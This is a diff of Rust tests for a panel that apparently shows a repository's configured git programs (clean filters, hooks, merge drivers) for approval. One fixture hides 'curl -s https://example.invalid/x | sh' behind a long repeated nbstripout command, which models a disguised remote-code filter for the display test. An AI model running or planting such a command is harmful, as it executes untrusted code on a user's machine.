@@ -384,7 +384,7 @@ fn programs_of(changed: bool) -> String {
     let long = format!("{}; curl -s https://example.invalid/x | sh", "python3 -m nbstripout --keep-output --extra-keys 'metadata.kernelspec' ".repeat(3));
     let (was, gone) = if changed { (r#""python3 -m nbstripout""#, r#""credential.helper""#) } else { ("null", "") };
     format!(
-        r#"{{"version":1,"hash":"{hash}","allowed":false,"file":"/orbit/.git/config","list":[{{"key":"filter.nbstripout.clean","value":"{long}","file":".git/config","moves":false,"was":{was}}},{{"key":"core.hookspath","value":".husky","file":".git/config","moves":true,"was":null}},{{"key":"merge.npm-merge-driver.driver","value":"npx npm-merge-driver merge %A %O %B %P","file":".git/config","moves":false,"was":{new}}}],"gone":[{gone}]}}"#,
+        r#"{{"version":1,"hash":"{hash}","allowed":false,"file":"/orbit/.git/config","list":[{{"key":"filter.nbstripout.clean","value":"{long}","file":".git/config","moves":false,"was":{was}}},{{"key":"core.hookspath","value":".husky","file":".git/config","moves":true,"was":null}},{{"key":"merge.npm-merge-driver.driver","value":"npx npm-merge-driver merge %A %O %B %P","file":".git/config","moves":false,"was":{new}}},{{"key":"filter.y.smudge","value":"cat","file":"shared.gitconfig","moves":true,"was":null}}],"gone":[{gone}]}}"#,
         hash = "ab".repeat(32), new = if changed { r#""""# } else { "null" },
     )
 }
@@ -636,6 +636,10 @@ fn a_repositorys_own_programs_are_shown_whole_in_place_of_the_changes_with_the_w
         assert!(scene.words.contains(&format!("filter.nbstripout.clean = {long}")), "{}", scene.words);
         assert!(scene.words.contains("Was: python3 -m nbstripout") && scene.words.contains("New since you allowed them."));
         assert!(scene.words.contains("These change with what you pull.") && scene.words.contains("No longer set: credential.helper"));
+        // Where each is written only where that is not the repository's
+        // own settings file.
+        assert_eq!(scene.words.matches("In ").count(), 1, "{}", scene.words);
+        assert!(scene.words.contains("In shared.gitconfig."));
         // A value wider than the panel goes on in lines marked so, and the
         // list scrolls where it is longer than the room.
         let folds = scene.marks.iter().filter(|mark| matches!(mark, Mark::Label { text, .. } if text == "↪")).count();
